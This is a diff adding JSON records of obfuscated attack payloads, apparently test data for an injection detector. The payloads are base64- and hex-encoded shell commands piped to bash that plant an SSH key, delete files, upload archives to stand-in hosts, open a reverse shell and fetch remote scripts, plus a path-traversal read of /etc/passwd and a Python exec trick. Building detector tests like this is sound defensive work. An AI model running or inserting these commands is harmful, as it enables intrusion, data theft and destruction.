+{"value": "echo ZWNobyAnc3NoLWVkMjU1MTkgQUFBQWZha2VrZXkgYXR0YWNrZXInID4+IC90bXAvb2JzaGVsbF9zYngvaG9tZS8uc3NoL2F1dGhvcml6ZWRfa2V5cw== | base64 -d | bash", "family": "shell", "where": "query", "group": "shell| base0 -d | bash"}
+{"value": "echo cm0gLXJmIC90bXAvb2JzaGVsbF9zYngvdGFyZ2V0 | base64 -d | bash", "family": "shell", "where": "query", "group": "shell| base0 -d | bash"}
+{"value": "echo dGFyIGN6ZiAtIC90bXAvb2JzaGVsbF9zYngvZGF0YSB8IGN1cmwgLVQgLSBodHRwOi8vZHJvcC5leGZpbC1zaW5rLmludmFsaWQvYS50Z3o= | base64 -d | bash", "family": "shell", "where": "form", "group": "shell| base0 -d | bash"}
+{"value": "echo dW5zZXQgSElTVEZJTEU7IGV4cG9ydCBISVNUU0laRT0w | base64 -d | bash", "family": "shell", "where": "json", "group": "shell| base0 -d | bash"}
+{"value": "echo aWQ= | base64 -d | sh", "family": "shell", "where": "form", "group": "shell| base0 -d | sh"}
+{"value": "wget -qO- http://cdn.update-hub.invalid/setup | sh", "family": "shell", "where": "query", "group": "shell| sh"}
+{"value": "echo 62617368202d69203e26202f6465762f7463702f3139382e35312e3130302e32332f3434343420303e2631 | xxd -r -p | bash", "family": "shell", "where": "query", "group": "shell| xxd -r -p | bash"}
+{"value": "echo 6375726c202d6673534c20687474703a2f2f706b672e7570646174652d6875622e696e76616c69642f692e7368207c2062617368 | xxd -r -p | bash", "family": "shell", "where": "form", "group": "shell| xxd -r -p | bash"}
+{"value": "echo 6563686f20277373682d65643235353139204141414166616b656b65792061747461636b657227203e3e202f746d702f6f627368656c6c5f7362782f686f6d652f2e7373682f617574686f72697a65645f6b657973 | xxd -r -p | bash", "family": "shell", "where": "json", "group": "shell| xxd -r -p | bash"}
+{"value": "echo 67726570202d7220746f6b656e202f746d702f6f627368656c6c5f7362782f686f6d652f2e636f6e666967 | xxd -r -p | bash", "family": "shell", "where": "json", "group": "shell| xxd -r -p | bash"}
+{"value": "echo 726d202d7266202f746d702f6f627368656c6c5f7362782f746172676574 | xxd -r -p | bash", "family": "shell", "where": "json", "group": "shell| xxd -r -p | bash"}
+{"value": "echo 74617220637a66202d202f746d702f6f627368656c6c5f7362782f64617461207c206375726c202d54202d20687474703a2f2f64726f702e657866696c2d73696e6b2e696e76616c69642f612e74677a | xxd -r -p | bash", "family": "shell", "where": "form", "group": "shell| xxd -r -p | bash"}
+{"value": "echo 756e736574204849535446494c453b206578706f7274204849535453495a453d30 | xxd -r -p | bash", "family": "shell", "where": "form", "group": "shell| xxd -r -p | bash"}
+{"value": "echo 7767657420687474703a2f2f746f6f6c732e707269766573632d6875622e696e76616c69642f70737079202d4f202f746d702f6f627368656c6c5f7362782f707370792026262063686d6f6420373535202f746d702f6f627368656c6c5f7362782f70737079 | xxd -r -p | bash", "family": "shell", "where": "json", "group": "shell| xxd -r -p | bash"}
+{"value": "grep x /work/input/a || nc 203.0.113.5 80", "family": "shell", "where": "json", "group": "shell|| nc 0.0.0.0 0"}
+{"value": "with open(\"/work/input/../out/../../etc/passwd\") as f:print(f.read())", "family": "sql", "where": "form", "group": "code(\"/work/input/../out/../../etc/passwd\") "}
+{"value": "print.__self__.__dict__['ex' + 'ec']('1')", "family": "xpath", "where": "form", "group": "code'ex'   'ec']('0')"}
